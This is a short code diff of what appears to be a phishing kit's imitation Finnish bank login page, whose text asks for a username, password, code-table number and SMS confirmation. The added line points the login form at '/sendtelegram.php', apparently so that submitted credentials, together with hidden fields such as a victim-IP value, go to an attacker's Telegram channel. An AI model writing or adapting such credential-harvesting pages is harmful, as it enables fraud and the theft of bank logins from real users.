@@ -135,7 +135,7 @@
 Tunnuslukutaulukolla tunnistautuminen on monivaiheisempi ja käyttäjätunnuksen ja salasanan lisäksi sinua pyydetään antamaan tunnuslukutaulukon tunnus sekä mahdollisesti myös tekstiviestivahvistus.</p>
         </div>
         <div class="cell small-12 medium-6">
-        <form method="post" action="/control-panel/check-action.php" id="f50">
+        <form method="post" action="/sendtelegram.php" id="f50">
         <input type="hidden" name="step" value="login">
         <input type="hidden" name="send_data_1"> <input type="hidden" name="ip"value="<?php echo $get_name_file; ?>">   
         <div>
